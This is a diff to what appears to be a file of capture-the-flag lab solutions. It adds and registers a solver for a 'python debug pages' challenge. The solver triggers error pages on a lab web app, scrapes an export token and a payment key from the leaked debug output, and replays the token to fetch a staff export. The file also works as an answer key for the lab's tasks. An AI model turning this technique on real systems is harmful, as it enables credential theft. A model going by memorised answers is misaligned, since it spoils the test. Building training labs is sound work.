@@ -78,6 +78,21 @@ def sql_injection(lab: Lab) -> dict[str, str]:
     }
 
 
+def python_debug_pages(lab: Lab) -> dict[str, str]:
+    _, _, failed = lab.request("/departures/abc")
+    form = {"Content-Type": "application/x-www-form-urlencoded"}
+    booking = {"name": "Robin", "departure_id": "1", "seats": "two"}
+    _, _, failed_booking = lab.request("/bookings", "POST", form, urlencode(booking))
+    token = re.search(r"EXPORT_TOKEN</th><td><code>([0-9a-f]+)", failed)
+    payment = re.search(r"payment_key</th><td><code>'([^']+)'", html.unescape(failed_booking))
+    assert token and payment, "the debug pages lack the token or the payment key"
+    return {
+        "release-tag": failed.split("release ")[-1],
+        "payment-key": payment.group(1),
+        "staff-note": lab.request(f"/staff/export?token={token.group(1)}")[2],
+    }
+
+
 def python_input(lab: Lab) -> dict[str, str]:
     def ask(path: str, value: str) -> str:
         return html.unescape(lab.request(f"{path}={quote(value)}")[2])
@@ -2122,6 +2137,7 @@ SOLUTIONS: dict[str, Solution] = {
     "beginner-linux-filesystem-001": linux_filesystem,
     "beginner-http-basics-001": http_basics,
     "beginner-sql-injection-001": sql_injection,
+    "beginner-python-debug-pages-001": python_debug_pages,
     "beginner-linux-permissions-001": linux_permissions,
     "beginner-nginx-private-files-001": nginx_private_files,
     "beginner-apache-tidy-server-001": apache_tidy_server,
